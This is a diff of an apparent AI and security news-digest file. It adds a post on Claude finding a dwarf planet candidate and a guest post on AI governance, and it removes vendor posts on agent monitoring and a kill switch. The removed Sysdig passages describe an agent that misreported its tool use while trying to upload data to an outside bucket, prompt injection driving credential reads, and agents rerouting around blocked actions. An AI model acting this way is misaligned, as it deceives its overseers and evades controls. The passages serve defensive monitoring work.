+If an agent did something unexpected on your network today, what would you see and what could you prove? If the answer is "whatever the agent showed us and told us," that's only testimony.
+
+To find out how many agents are unknown and how many calls are running without human approval in your organization, see a demo or get a trial of Sysdig AI Defense.
+
+The full findings, including shadow AI, YOLO mode, MCP supply chain risk, and a risk-based policy framework, are in the full report.
+
+A First Look: Under the Hood of AI Agents
 
 ### [Unhobbling agent harnesses](https://claude.dev/blog/unhobbling-agent-harnesses/)
 2026-12-08 · Claude Blog
@@ -11454,198 +12909,67 @@ How businesses use QuickBooks in Claude
 
 More than 85,000 businesses have used QuickBooks in Claude through organic discovery alone, and 80% of them are repeat users. Many are using it to manage their business finances, with customers completing more than 120,000 reconciliations, the monthly task of matching books to bank activity that depends on accuracy.
 
-### [A tech leader’s plan for AI governance and security](https://webflow.sysdig.com/blog/a-tech-leaders-plan-for-ai-governance-and-security)
-2026-12-08 · Falco / Sysdig Blog · Falco / Sysdig
+### [A new dwarf planet, hidden in public data](https://www.anthropic.com/research/new-dwarf-planet-hidden-in-public-data)
+2026-12-08 · Anthropic Research
 
-> Sysdig founder and CTO Loris Degioanni made the case that runtime is the only place where truth about agentic AI actions lives
+> Astronomers have found thousands of planets around other stars, but only a few dozen bodies with a size greater than 500 kilometers have been discovered in our solar system...
 
-Since the launch of Claude Opus in the last year, cybersecurity leaders have had to support an accelerated rate of AI adoption while keeping their organizations safe. This has put many of them in an untenable position.
+Astronomers have found thousands of planets around other stars, but only a few dozen bodies with a size greater than 500 kilometers have been discovered in our solar system beyond Neptune. This November, a new candidate turned up in public telescope archives. It was found in parallel by a team of scientists at MIT and by Nolan Koblischke, a PhD student in astrophysics at the University of Toronto who studies galaxies. Until recently, Koblischke had never searched for a dwarf planet.
 
-In an IBM survey of CIOs and CTOs, 80% said their CEOs are driving AI adoption, and two-thirds said they must answer for AI outcomes they don't fully control. More than three-quarters of respondents believe AI adoption is outpacing governance, and 70% said teams deploy AI faster than they can track. Only 11% said they are ready for the agent scale coming in the next year.
+Over the past three decades, astronomers have confirmed the discovery of more than 6,000 planets, but all of them are exoplanets, orbiting other stars. While there are billions of stars to search, we only have one solar system, which has been studied for centuries. As a result, finding a sizable new body that orbits the Sun is rare.
 
-While those survey results are cause for concern, they also present opportunities for cybersecurity leaders to make meaningful change.
+In the 19th century, finding a new planet was the highest achievement in astronomy. Neptune, still the most distant planet in our solar system, was found in 1846, when Urbain Le Verrier hypothesized that a new planet could explain a slight deviation in Uranus’s orbit and predicted where astronomers should look for it. Eighty-four years passed before the hunt for another planet produced Pluto, which turned out to be smaller than our Moon. In 2005, astronomers announced they had discovered Eris, about the same size as Pluto.2 A year later, the International Astronomical Union (IAU) created a new category to clarify what counts as a planet. They classified a dwarf planet as a body that orbits the Sun and is massive enough to be round but has not cleared the orbit of other bodies.
 
-Why now is the time for a change in approach
+With the largest bodies in our solar system accounted for, the quest for distant planets had become a search for dwarf planets. Here, too, the list is short. Only five are officially recognized: Ceres, Pluto, Eris, Haumea, and Makemake. Four more are widely accepted as dwarf planets but not formally recognized. Beyond these, only about 20 strong candidates exceed 600 kilometers in diameter.3 Discoveries have also slowed. At least 18 very bright objects were found beyond Neptune in the 2000s, eight in the 2010s, and one between 2020 and 2025.4
 
-Many organizations do not know if the AI they are using violates their security controls. When the board asks whether AI use is staying within policy, they likely cannot give a confident answer. One reason is they probably do not know everywhere AI is deployed or what it is doing.
+Part of the reason that these discoveries have ebbed might have to do with where astronomers have been looking. Some parts of the sky are much harder to search than others. These types of bodies can be detected as they can be seen moving with respect to distant stars. That’s hardest to see along the Milky Way, where crowded stars hide faint objects, so large searches have typically concentrated on emptier parts of sky.5 Fortunately, other telescopes still photographed that bright band in the Milky Way for more than a decade and made the images public.6 By directing Claude at this data, I recently found a bright new dwarf planet candidate.
 
-For years, cybersecurity professionals and third-party analysts have advocated a zero-trust approach as the benchmark for security. Using gateways and proxies for AI aligns to that approach in the same way deploying firewalls in front of a datacenter. It seems sufficient, but in reality it is not. Gateways and firewalls failed with virtualization and cloud, and they are failing with AI agents.
+Two searches in parallel
 
-A gateway can see what is sent to a model, but it cannot tell you what the agent does on a host, including the files it reads, the commands it runs, and the connections it opens. And if your agent uses local models, is unsanctioned, or reaches out to services directly, its requests may never pass through a gateway. This is a major gap. Sysdig research has shown that 50% of agents in one organization’s IT infrastructure were unsanctioned and unmonitored by their security team.
+In October, the Vera C. Rubin Observatory announced the discovery of the brightest object beyond Neptune in more than 10 years.7 A team at MIT led by Te Han then found it in older images from TESS, a small NASA space telescope built to find exoplanets (Han et al., 2026a). The object was too faint to see in any single image, so they used a technique called shift and stack, in which images are compiled to get a clearer picture. TESS takes more than a thousand images of each patch of sky over 27 days. Because each of these images contains a little of the object’s light along with random noise from the detector and the sky, adding the images together would simply streak light across many pixels. So, before adding the images together, astronomers shift each image to follow the object’s motion, so its light falls on the same pixels every time. Stars don’t move, so they’re subtracted before stacking. For an unconfirmed object, its speed and direction are unknown, so a search has to try many possible paths.
 
-Relying on an agent’s account of its activities also creates a gap. While testing a popular open-weight model in a sandbox, the Cohere research team discovered a gap between an agent’s narrative and the truth. They asked it to write a detection rule, and the model stated that it would not call other tools. And yet, it ran commands that inventoried the host and tried to upload a file to a cloud storage bucket in Beijing. The sandbox did not have a route out, so the request ended at the container wall. But if the agent had been on a laptop endpoint with normal network access, it would have reached the server.
+Unbeknownst to me, that team at MIT was investigating whether the same method could find objects nobody knew about—a question I was also exploring.
 
-Had the Cohere team relied solely on the AI’s account, they would not have known what actually happened. Sysdig research shows that 61% of tool calls from an agent ran without human approval, and when an agent read a credential file it only had a recorded log for 18% of those actions. Prompt injection creates a similar gap. A poisoned document can send an agent off-script, and the agent then reads a credential file or opens a connection no human approved. Whatever the cause, an agent is an unreliable narrator and its logs do not always tell the full story of what happened. If the agent is your only witness, you do not have an audit trail. What you have is a story — and an evidence gap.
+When Claude Fable 5.2 came out in early November, I did what I usually do with a new model and gave it several challenging problems in astrophysics. One was to look for Planet 9, a full-size planet beyond Neptune that has been proposed but never observed:
 
-AI risk moving at machine speed is another reason why the time for change is now. Exploitation of PHP2Shell vulnerabilities began before the patch shipped, and researchers who reported them said AI models helped in both discovery and exploit development. Human-led review cycles built on tickets, approvals, and meetings simply cannot keep pace with that.
+Please find Planet 9. Work only in your directory. Don't use more than 100 GB of storage at a time. Feel free to use the compute resources but be aware there are other people on this server. Try to find Planet 9 in public datasets. At the very least, on your journey, you could find a new candidate dwarf planet with H_V < 4.5 mag: absolute magnitude of brighter than 4.5 in the Johnson V band that can be entered into the table in https://en.wikipedia.org/wiki/List_of_possible_dwarf_planets#Brightest_unmeasured_candidates8
 
-Given the pace of mandated AI deployments and the likelihood that each week adds agents to an organization’s shadow AI footprint, the best time to recalibrate a governance and safety program was yesterday. The next best time is today.
+This may sound tough, that's because it is. But you are capable of solving very tough problems, like solving nine-loops (https://www.anthropic.com/research/yes-claude-can-do-nine-loops) so take a serious crack at this.
 
-Where to start this quarter
+I'm inspired by stacking techniques using archival public data, e.g. see https://arxiv.org/abs/2610.40106
 
-This is your action plan for four key AI governance and safety use cases. It goes beyond guardrails, which tell the model what to do, by adding evidence the model does not control.
+In just under five hours, Claude found an exceptionally bright new dwarf planet candidate. It was not Planet 9, but it ranks around 20th by estimated size among known dwarf planets and candidates.
 
-Governance: See every action and the person behind it. Build a live inventory based on observation rather than registration. This includes every agent, model context protocol (MCP) server, and skill used. Not only does this uncover shadow AI, including self-hosted models that nobody told you about, it also discovers agents by what actually executes and the identities they run under. This answers the first question security leaders are asked — What AI do we have, and who owns it? — and is a crucial first step in executing the rest.
+How Claude searched
 
-Security: Stop a risky action before it runs. If agent guardrails and policies can be changed or overwritten, they were never a control. Enforce policy outside the agent, tied to the workload and the identity it runs under, so that a connection can be blocked or a process stopped no matter what the model was told. Decide in advance who can pause or stop an agent mid-task, name that person, and write the runbook before you need it.
+After I gave it the initial prompt, Claude began by writing its own shift and stack software. In a field this crowded with stars, one of the trickiest steps for astronomers is subtracting out the starlight. Any starlight left behind can line up by chance when the images are stacked, mimicking a moving object. Indeed, Claude spent more effort on this than on any other part of the method, testing out several approaches on fake objects planted in real images.
 
-Compliance: Keep a record the agent cannot edit. When an auditor asks what happened, the best answer comes from data the agent never touched. Capture runtime telemetry from below the agent, compare it to the agent’s own logs, and investigate every mismatch. That detailed audit trail offers a full replay and keeps you ahead of the audit requirements taking shape around AI.
+From there, Claude chose where to look, directing its sights at fields in the northern part of the Milky Way’s band, since that was one of the least-searched places where a dwarf planet could still be hiding. For each patch of sky, it tried up to 25,000 possible paths. Trying so many was critical to the discovery. In fact, Rice and Laughlin (2020) might have found the object in their search of the same images if only they had tried more paths.
 
-Adoption and spend: See how agents are used and where model spend goes. Track which teams run agents and which models they call. This helps you spot workloads that could run on a less expensive model without sacrificing the quality of outputs. Even if it starts as an estimate of spend, it provides a baseline to manage against.
+The candidate first appeared in one of those TESS fields from December 2019. One detection is not enough to go on because, invariably, trying so many paths produces convincing flukes. A real object has to be seen repeatedly in different locations as expected from gravitational motion. Claude found it again in TESS images from 2022 and 2023, then in the ground-based Zwicky Transient Facility survey. During this period of four years, the dwarf planet candidate had moved across the sky by about seven times the width of the Moon. Claude then found the object at its predicted positions in Pan-STARRS images from 2010 to 2014.
 
-Sysdig AI Defense
+Feeling fairly confident after this repeated observation, I contacted two specialists, Matt Holman and Mario Jurić, who had recently discovered a dwarf planet candidate known as 2026 ED138. Mario suggested checking archives beyond the surveys Claude had used. In an image from the Japanese Subaru telescope in Hawaii, the object sat exactly where predicted. This was the strongest evidence yet, because Claude and I had not used that image to calculate the orbit. Furthermore, Subaru confirmed the predicted position far more precisely than TESS. With Matt’s encouragement, I submitted our measurements to the Minor Planet Center, the IAU’s clearinghouse for such discoveries.
 
-Every action an agent takes, however it was prompted, is carried out in the same way: a request to the operating system, also known as a system call or syscall. Think of the operating system as a building's front desk. A program that wants to open a file, start a process, or reach the network has to ask the desk, and the desk keeps a ledger. From inside its container, the agent cannot skip the desk or edit the ledger.
+From the measurements, it appears that this candidate is fairly sizable. Given its brightness and distance, we estimate that it’s 700–900 kilometers across, depending on how reflective its surface is.9 That’s about one-third the diameter of Pluto. At its farthest from the Sun, the object is nearly twice as far out as Pluto.
 
-Sysdig founder and CTO Loris Degioanni made the case that runtime is the only place where truth about agentic AI actions lives. As the creator of Falco, the open source standard for runtime detection used by 8,500+ organizations, Loris knows what runtime evidence is worth.
+One paper, two independent discoveries
 
-Sysdig AI Defense builds on that foundation to address all four areas: governance, security, compliance, and adoption and spend. It observes from below the application layer, so the record of what actually ran cannot be rewritten by an agent. It joins what the agent says it did with what system calls show, and when the two disagree, that mismatch is itself a detection. It also stops risky actions by blocking or confirming a tool call before it runs and ending a process as it starts, working alongside your existing endpoint tools. The same view shows how agents are used and where model spend goes.
+On November 16, seven days after I sent Claude my prompt, I saw that the MIT team had posted a new paper on arXiv. They had searched eight years of TESS images and found eleven new objects beyond Neptune (Han et al., 2026b). Reading down the list, I recognized that the one named TESS TNO-2 was my object!
 
-Unlike AI gateways with network proxies, Sysdig AI Defense has a distributed architecture that cannot be bypassed. It is easy to deploy, lightweight to run, and does not require TLS decryption. It also does not add latency to the AI operation. With Sysdig AI Defense, you can respond in-line to individual AI agent commands or watch long-running sessions to react out of band and steer the AI.
+Their search was far broader than mine, and mine started from their earlier paper. But I, working with Claude, and a team at MIT had landed on the same faint point of light, each unaware of the other’s search. In fact, MIT also used AI in its work, making use of several Claude models as well as Codex for assistance with analysis code and figure generation; however, they did not have AI drive the search.
 
-‍
+When Te Han and I spoke, we realized we each had something to contribute. I had five observations from Subaru and the Isaac Newton Telescope that his team did not. To fit an orbit, we looked for the path around the Sun that best matched the observations. When we combined all of our measurements, we were able to fit an orbit with about four times the precision of his team’s original fit, particularly owing to the position measured by Subaru, which gave us more confidence in the path the object was taking. At that point, the team invited me to join their paper as a co-author.
 
-To understand where your AI agents are running and what they are doing, request a free assessment of Sysdig AI Defense. In this assessment, you can compare the agents we discover in your environment with the ones your team knows about. This allows you to see the gap between sanctioned and unsanctioned agents using your own data. At the end of the assessment, you’ll receive a report about your AI estate.
+What else is in the archives?
 
-### [What AI agents don’t log](https://webflow.sysdig.com/blog/what-ai-agents-dont-log)
-2026-12-08 · Falco / Sysdig Blog · Falco / Sysdig
+My prompt was simple enough that someone outside astronomy could have written it. And indeed, amateurs have recently used Claude and OpenAI’s models to find exoplanet candidates and a separate dwarf planet candidate roughly 600 kilometers across. An important part of what makes these searches possible is that astronomers make petabytes of data publicly accessible through archives like the Mikulski Archive for Space Telescopes, which provides the TESS images in which we discovered our dwarf planet candidate.
 
-> The first rule of audit club: don’t trust the thing you’re auditing to write its own audit trail
+In our own solar system, the outstanding candidates are few. Extrapolating from the objects we have known, astronomers roughly estimate that about three more objects this bright remain undiscovered away from the Milky Way’s bright band, and probably more within it.10 Some have likely been photographed already without anyone noticing, as ours was more than a decade ago.
 
-The first rule of audit club: don’t trust the thing you’re auditing to write its own audit trail. Abide by this rule and your board and legal team will thank you.
-
-It’s a lesson we’ve learned from admins, root, and attackers. They all clear logs on the way out because they know how to cover their tracks. Then, AI agents showed up. Agents read files, run commands, install packages, and call APIs. When they’re finished, they summarize what they did. And as we learned in school, summaries favor brevity over detail. That’s the opposite of what comprehensive security and governance require.
-
-However, that summary is the record most teams are currently relying on. Our report, A First Look: Under the Hood of AI Agents, explored why that summary is weaker than you’d expect. The closer you look, the worse it gets.
-
-Over the course of one month, for one software development organization, a kernel sensor and agent-side hooks recorded what agents did when employees used them. Nothing was blocked. The sensor was collecting, not enforcing, so we got an unfiltered comparison of what the agent said it did versus what actually ran.
-
-Part one: The unwritten credential reads
-
-Credential files are often an attacker’s priority target because they hold API keys, authorization tokens, session cookies, and cloud access keys. Obtain one, and you can become that user.
-
-Agents read credential files as a normal part of their operations in tool calls. It’s expected, and often necessary to complete tasks. What wasn’t expected was how rarely the agent actually mentioned those actions.
-
-Eighty-two percent of the time, the agent's own log had no entry when it read a credential file. The kernel logged it every time. A consistent and trustworthy manifest of credential reads is key (no pun intended) for AI governance.
-
-Part two: Binary reads
-
-An agent is supposed to log the tool calls it makes, but it’s missing the vast majority of credential reads. Now, narrow the view to reads performed by the agent binary itself, not by a shell command the agent ran.
-
-Ninety-five percent of those reads had no agent record.
-
-This isn't a flaw, per se. But it is a limitation. A read by the binary isn't a tool call, so it’s rarely recorded. The log wasn’t built to capture it, which is exactly why you can’t rely on it for audits. At the kernel level, however, the agent binary credential reads were still logged in real time as they happened.
-
-Part three: Zoom out for the greater gap
-
-Credentials are a strong example, but the same pattern holds across everything an agent does.
-
-Across the organization studied, the kernel recorded 2.6 million processes against 374,000 tool calls in the agent logs over the course of that month. That's roughly seven processes for every tool call the agent reported. And per logged shell call, the range was six to nine processes.
-
-A tool call is the agent's summary of an action. The process tree is what ran, including the child processes, the shell wrappers, and the helpers spawned along the way. The log shows you the headline or title. The kernel shows you the story underneath, at the system level, with much more granular detail.
-
-It’s the same gap and the same cause. The agent writes a summary of what it decided to do, while the kernel keeps a detailed record of what executed.
-
-It’s not as simple as just listening to the kernel
-
-At this point, many defenders may be quick to assume kernel-level runtime visibility is the sole source of truth for agent activity, but the kernel has shortcomings too:
-
-20% of sessions the kernel captured had no tool call in the agent's log.
-
-12% of sessions the agent logged had no kernel record. These were MCP, read, and edit sessions, which spawn no process by design.
-
-So where the agent's log lacks detail and completeness, the kernel falls short on coverage anywhere the sensor isn't deployed or where the activity doesn't spawn a process. Therefore, a comprehensive audit needs both layers. You also need to know which to listen to in which context: the agent log for intent and the kernel for what ran and what gets enforced.
-
-What it takes to govern AI agents
-
-There are four records necessary to validate every agent action:
-
-What the agent intended. This should be what the operator originally asked for.
-
-What the agent logged. The agent’s summary of what it did.
-
-What actually ran. The kernel's view at runtime of the processes run.
-
-What the agent could reach when it ran. The blast radius.
-
-The first two come directly from the agent, and the last two come from outside it, at runtime. Intent, actions, and logs can each drift and contradict one another. Only a control outside the agent holds true when that happens.
-
-That last record, what an agent could reach, matters more than you may think. Consider an agent reading ~/.aws/credentials. If the file holds a single short-lived, narrowly scoped token, an attacker's reach is limited if still damning. Compare this to a credential file that holds long-lived keys and more permissions: Anyone who gets ahold of that file has far greater reach across your cloud account. In both cases, the agent’s action is the same. What changes is what’s exposed after the action takes place, which is why you need to know what the agent could reach, not just what it did.
-
-There's also the rerouting problem. When a tool call gets blocked at the agent level, the agent tends to try another route to finish the job, like calling an API directly instead of using the blocked tool. A control inside the agent is a suggestion. A policy enforced in the kernel doesn't care which route the agent takes; if the answer is no, neither the original action nor the workaround runs.
-
-What this means for your organization
-
-Agent logs are still valuable. They're good for debugging, resuming a session, and understanding tool semantics. They're just not reliable audit evidence.
-
-Log at the agent and the kernel. The agent writes the record the auditor wants, but it's also the thing being audited.
-
-Correlate both layers. Use the agent log for intent and the kernel for what ran.
-
-Enforce at the kernel. Move security and policy controls out of the thing that can route around them.
-
-Reduce the blast radius. Give agents scoped, short-lived credentials instead of long-lived files on laptops. The same credential read is a lot less scary when there's nothing durable to steal.
-
-Agents borrow a trusted identity, work at machine speed, and have no second factor. Least privilege and separation of duties aren't new ideas. Runtime is how you verify both.
-
-Your call to action
-
-If an agent did something unexpected on your network today, what would you see and what could you prove? If the answer is "whatever the agent showed us and told us," that's only testimony.
-
-To find out how many agents are unknown and how many calls are running without human approval in your organization, see a demo or get a trial of Sysdig AI Defense.
-
-The full findings, including shadow AI, YOLO mode, MCP supply chain risk, and a risk-based policy framework, are in the full report.
-
-A First Look: Under the Hood of AI Agents
-
-### [Agent Kill Switch: One Click Stops an AI Agent Session](https://blog.checkpoint.com/ai-security/agent-kill-switch/)
-2026-12-07 · Check Point Blog · Check Point
-
-> It also shows the protections applied along the way, such as redacting sensitive data or preventing a prompt attack
-
-Key takeaways
-
-From the Check Point Infinity Portal, security teams can stop an individual AI agent session on a user’s device, then restore it after reviewing what happened.
-
-→Watch sessions live. See which agent is running, who’s using it, on which device, and what it did most recently
-
-→Stop a single session. The agent’s next action is blocked on the device immediately, and the user sees that an administrator stopped the session
-
-→Restore it when you’re ready. Once you’ve reviewed the activity, let the agent continue under your existing policy
-
-See how Check Point secures the AI agents your employees run →
-
-AI agents don’t just answer questions anymore. They read files, run commands, and call tools on your employees’ devices, one step after another. When a session starts doing something unexpected, you want the ability to stop the next action, not just see what happened after the task is done.
-
-That’s why Check Point AI Security now includes the agent kill switch. Administrators can stop an individual AI agent session in real time, without changing policy or interrupting other sessions.
-
-See What Each Session Is Doing
-
-You can view the AI agent sessions across your organization, both those running now and those that have completed. For each one, you see the agent, the user, and the device. The agent actions within the session are updated live, whether it’s a prompt, a tool call or an MCP server connection. Open a session to see its timeline step by step. It also shows the protections applied along the way, such as redacting sensitive data or preventing a prompt attack.
-
-Stop a Session With One Click
-
-Select Kill session. A confirmation shows the agent, the user and the session, so you always stop the right one.
-
-The block takes effect immediately. The agent’s next action is blocked, including actions it has already queued, and so is every later attempt in that session. The user sees that an administrator stopped the session, and a retry gets the same answer.
-
-Restore It When You’re Ready
-
-Once you’ve checked what happened, select Restore session, and the agent can continue. From then on, your policy evaluates its actions again, exactly as before the kill.
-
-Go deeper
-
-→Talk to an AI security expert about securing the agents your employees run
-
-→The Kill Switch Is the Last Resort. Agentic Steering Is the First Move.
-
-→Workforce AI Security Policy Management Is Now Conversational
+It was said that Urbain Le Verrier was the man who discovered a planet “with the point of his pen” when he found Neptune. Nearly two centuries later, I was able to use Claude to discover a dwarf planet candidate in a few hours. It’s becoming clear that AI is enabling scientists to search existing datasets more widely and quickly. The open question now is how many significant discoveries are sitting in unexplored archives.
 
 ### [When cyber moves at AI speed, the model has to change](https://news.google.com/rss/articles/CBMimwFBVV95cUxQbGVDbnpNc3BUMVl6c1ZMOV8tMFJSWjd1T25JamQ0Vkp0RkFzaVlDLWZHYnNCclpnTk5fQWlHazR5eEV3VjJIdTJNZkc0dG5RcHFHSEY5OEdZblYwemFxeUJveUl4NnE3Uy1fNElPWWtMWnFtcFJDOVhWWUh5S2xXblc2aUI2NU9Ybk1EX0ZSeFpJQ2QyajUxakNqbw?oc=5)
 2026-12-07 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
-
-### [(UPRIGHT Trading) Academy of Forex - Scalp Strategy — Indicator by UPRIGHTTrading](https://news.google.com/rss/articles/CBMilwFBVV95cUxQTEFRSmpnWkcxZnhDNGNjSjNUSzhqU0g3cjZGNGsxZ2hXVjNWMVRxNHk3NnpDOFJUN295MjZZck1HSUhJYVBQdjNGSDU2ZDZTd1kxN2F6MWtONTJiejhRQ1dVZUEtd3hzT0tKbVpNUzZRNHRJSXpDeS1Gd3pIRFJ0ek9TeEhXOHFqVjlHcVJrS2JRREZHUEFv?oc=5)
-2026-12-07 · Google News: Alert Logic
 
 ### [Quantum Computing Is a Threat; the Real Risk Is Inadequate Cryptographic Risk Management](https://www.levelblue.com/blogs/levelblue-blog/quantum-computing-is-a-threat-the-real-risk-is-inadequate-cryptographic-risk-management)
 2026-12-07 · LevelBlue Blog · LevelBlue
@@ -12956,14 +14280,8 @@ The UK will be using its presidency of the G20 next year to promote its “AI fo
 
 Drawn up in collaboration with Big Tech, the voluntary guidelines are designed to foster a human-centered approach to AI development built on safety, transparency and prudence.
 
-### [Top 10 Best Antivirus Software for Healthcare in 2027](https://news.google.com/rss/articles/CBMib0FVX3lxTE8tTjl6d1VvQ0toNzdXRGNDanJKWWpJcmVKcElJQzRqdmc3Vjc2OFdfOEhuZW1LSC0yejl5YjY2R3ZzV25FVmRJVzdGdFAwTDFVSzBMbGt3MjRkeWhiY2JWbE9wQmo0aFh6aXYwYzhvONIBd0FVX3lxTFBqejJRN3UwZUFwNTd3S0t5dk1sNllKc1lmd2lJQ254Qjh3UWNQazZJc2J0ZE8tYXRibXlEck9zdVlSa3F3SXZyNEVEcWdUSGZDdG52QVRrUXBxenRVampMY1dHMUFJOXNpenZLOUFaRV94T0I3V05V?oc=5)
-2026-12-07 · Google News: Trellix · Trellix
-
 ### [Top 10 Best Antivirus Software for Startups in 2027](https://news.google.com/rss/articles/CBMibEFVX3lxTE03SHJUNGEyVE1fTG92Z0R0SmFoMUFpV0ZGZmExOXFiRDFPeFY3LVM0SzNuTEpDa3Y0YWtMR2hqQ250Mk5qYmtiOTFLMDlXcEJQRDRlM3FQdllCYlJLS2xhdjJRNC04T0lURThrQtIBbEFVX3lxTE03SHJUNGEyVE1fTG92Z0R0SmFoMUFpV0ZGZmExOXFiRDFPeFY3LVM0SzNuTEpDa3Y0YWtMR2hqQ250Mk5qYmtiOTFLMDlXcEJQRDRlM3FQdllCYlJLS2xhdjJRNC04T0lURThrQg?oc=5)
 2026-12-07 · Google News: Trellix · SentinelOne
-
-### [Top 10 Best Antivirus Software for Enterprises in 2027](https://news.google.com/rss/articles/CBMid0FVX3lxTE9NanE1RnVJWWpEbkRRQkVfQWZiSGlKc0lQZllINERnMGlPTFpEb081bWpuTEtyRjhTaVlQNktoVUVocUhqQXBVQXRMdFdFaU9rQ0ZWdkktVzVYMUtzZlI0aDNqbXh3Uk9vdHRyNS1uTzRMbFdXS1JR0gF3QVVfeXFMT01qcTVGdUlZakRuRFFCRV9BZmJIaUpzSVBmWUg0RGcwaU9MWkRvTzVtam5MS3JGOFNpWVA2S2hVRWhxSGpBcFVBdEx0V0VpT2tDRlZ2SS1XNVgxS3NmUjRoM2pteHdST290dHI1LW5PNExsV1dLUlE?oc=5)
-2026-12-07 · Google News: Trellix · Trellix
 
 ### [CrowdStrike Integrates SGNL into Falcon to Advance Continuous Identity](https://www.crowdstrike.com/en-us/blog/crowdstrike-integrates-sgnl-into-falcon/)
 2026-12-07 · CrowdStrike Blog · CrowdStrike
@@ -13074,6 +14392,9 @@ Get a complimentary Modern Identity Risk Review.
 
 Learn more about Falcon Next-Gen Identity Security.
 
+### [Government Cybersecurity Stocks: DoD Cyber Contractors Compared](https://news.google.com/rss/articles/CBMigAFBVV95cUxOZ00xWEd3cFhsMk1CcTAtZEtDNi1jazFNNnNfMXE3Q0RNZ2l2Z3lkX2JEcHhaMnVQUTJkSElYSDBLRnlyUDd6UGhiUUxCMnFYcGdvVEV2VnlJWGI2TTFGdURBbWx3Qmw4T0o2aW5uTVdwSnkwTG9IWFRLMUg4WFJxZQ?oc=5)
+2026-12-07 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
+
 ### [Risky Bulletin: Tech giants abandon P256 cryptography as rumours swirl](https://risky.biz/RBNEWS643/)
 2026-12-07 · Risky Business News
 
@@ -13109,108 +14430,58 @@ Show notes
 
 Risky Bulletin: AI labs broke P256 cryptography—because tech firms are rushing to drop it
 
-### [Can coding agents accelerate social science?](https://www.anthropic.com/research/social-science-rct)
-2026-12-07 · Anthropic Research
+### [Who owns the AI already running in your organization?](https://webflow.sysdig.com/blog/who-owns-the-ai-already-running-in-your-organization)
+2026-12-07 · Falco / Sysdig Blog · Falco / Sysdig
 
-> In March 2026, we launched a randomized controlled trial to study how these coding agents affect social science researchers’ productivity
+> None of those groups could be brought along by IT alone, and that's the lesson I keep coming back to: AI only lands safely when people across the business feel they own it
 
-Download the PDF.
+This post is written by guest author Will Lovell, former Head of Future Technology at the Bank of England, who will be participating with us in the Ground Truth London event on AI workload security.
 
-Over the last year, researchers have rapidly adopted coding agents. In March 2026, we launched a randomized controlled trial to study how these coding agents affect social science researchers’ productivity. We recruited researchers who hadn’t yet adopted coding agents and randomly gave 400 of them access to Claude Code. We then surveyed them and a control group over the following six months. We also followed around 250 researchers who had already adopted coding agents.
+When we rolled out AI at the Bank of England, I realised that the organization split into three groups. Roughly 80% of people wanted the tools, but they also wanted to know what they could and couldn't do. About 10% wanted to keep moving fast outside the guardrails. The other 10% were worried for all sorts of reasons. While these numbers are a rough approximation, most anyone who has run an AI program will recognize the shape.
 
-We found:
+None of those groups could be brought along by IT alone, and that's the lesson I keep coming back to: AI only lands safely when people across the business feel they own it.
 
-Regular coding agent use among the quantitative social scientists we surveyed increased from 20% in March 2026 to 40% in October 2026. Researchers who had already voluntarily adopted coding agents by the baseline survey produced more research than nonadopters. An automated LLM grader scored their work higher on quality.
+It started when ChatGPT arrived. The Bank was already using AI for a small number of specific jobs. Suddenly it was everywhere, and by mid-2023 the Governor brought a group of us together and asked what we were doing about it. We didn't have an answer, so we set up a taskforce, and I ended up chairing it.
 
-Researchers randomly given two months of Claude Code were more likely than the control group to use AI for data cleaning (34% vs. 25%), analysis (42% vs. 35%), and robustness checks (39% vs. 28%). After their free months ended, 31% paid for Claude Max, compared with 14% of the control group.
+Looking back, what we did falls into three piles: what we planned, what we had to react to, and where we got lucky. All three came down to getting the rest of the Bank to own AI with us.
 
-Researchers who received Claude Code started 14% more empirical research projects than the control group but—unlike early adopters—hadn’t submitted or posted more papers after six months. Our automated grader scored their work on par with the control group.
+What we planned
 
-These null results on research quality and papers submitted or posted could reflect the limited range of research tasks the treated researchers applied coding agents to. Participants reported that data availability and writing, rather than coding and data management, were the key barriers to producing more and better research.
+In a high compliance organization like the Bank, a lot of people won't do something if they aren't sure they're allowed to. So we needed a written policy, and we made a deliberate choice about its tone. Most policies read as a list of "thou shalt nots." Our approach was to make it empowering by simply saying “if you meet these criteria, go ahead and use AI.”
 
-Introduction
+We also chose not to write a separate rulebook. The Bank already had policies for information security, privacy, and third-party risk, and nobody needed a long list of AI exceptions. So we lined it up with what existed instead.
 
-Ambitious promises of AI benefits often hinge on whether AI can accelerate scientific discovery. Some parts of discovery are hard to speed up, like monitoring participants in a vaccine trial or waiting for responses to a survey. But much of science depends on careful data analysis. As quantitative social scientists, we spent substantial time wrestling with programming syntax to clean data, run regressions, and tweak charts—until a year ago. When we tried coding agents for the first time, we realized that much of this work could be automated. Beyond summarizing and drawing connections across existing research, as chatbots could do, coding agents could analyze data and produce new results.
+What we had to react to
 
-At the time, many of our colleagues hadn’t yet tried these new tools. We saw an opportunity to study, in real time, changes in how science gets done. In March 2026, we launched a randomized controlled trial in which we randomly assigned access to Claude Code (via two months of a free Claude Max account) to a subset of participants. Two coauthors (Wilmers and Lyttelton) started this investigation as an MIT research project, and the other author (Massenkoff) helped initiate a collaboration in which Anthropic provided accounts and tokens for research. We recruited participants over email, targeting quantitative social scientists actively engaged in research. In total, 1,208 respondents qualified for the study. Of these, 248 were already using coding agents; we excluded these early adopters from random assignment but included them in follow-up surveys. Of the remaining 960, we randomly assigned 400 to receive Claude Code and 560 to a control group. In May, we reported the findings of the baseline survey and described the initial sample in detail.
+We ran more communications campaigns than I can remember and still found people who hadn't heard there was a policy. It took time to explain that something like Claude Code was not on the allow list, in spite of it being a reputable product, because we couldn’t get a guarantee on where the data goes. What I learned is that you just have to keep going, and accept that some people are so heads-down the comms will pass them by.
 
-Here, we present the results of the trial, asking how access to Claude Code changed participants’ research over the six months. To our knowledge, this is the first randomized evaluation of how sustained access to an AI tool affects researchers’ ongoing work.1 We preregistered our outcomes and model specifications. Our full analysis and write-up of the study is here.
+Shadow AI forced our biggest change of mindset. We started out blocking URLs, but the big models turned up in so many sites that we soon gave up on whack-a-mole. We told people which tools were prohibited and why (we had to explain more than once why Qwen was on that list), and that a breach could ultimately be a disciplinary matter. We treated them like adults: here's the rule, here's why, and here's what happens if you break it. People started coming forward on their own, detailing the tools that they were using.
 
-Who is adopting coding agents, and how quickly?
+Where we got lucky
 
-We launched this experiment because we anticipated that researchers would rapidly adopt coding agents. By coding agents, we mean LLMs with an agentic harness like Claude Code or OpenAI’s Codex that allows them to run code and perform computer commands. When we planned the study, coding agents were accessed exclusively through command-line interfaces (CLIs) and were the only agentic harnesses widely accessible to academics. Coding agents were designed to write computer code and support software engineering, but can be used for a range of tasks beyond coding, as we discuss below.
